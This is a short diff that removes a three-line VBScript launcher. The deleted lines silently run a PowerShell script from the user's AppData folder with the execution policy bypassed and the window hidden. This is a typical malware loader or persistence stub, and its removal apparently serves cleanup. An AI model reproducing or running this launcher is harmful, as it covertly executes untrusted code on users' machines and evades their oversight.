@@ -1,3 +1,0 @@
-On Error Resume Next
-Set heukskdkf = CreateObject("WScript.Shell")
-heukskdkf.run "powershell.exe -ep bypass -file """ +heukskdkf.expandEnvironmentStrings("%appdata%") +"\Microsoft\Windows\default_an.ps1""", 0, true
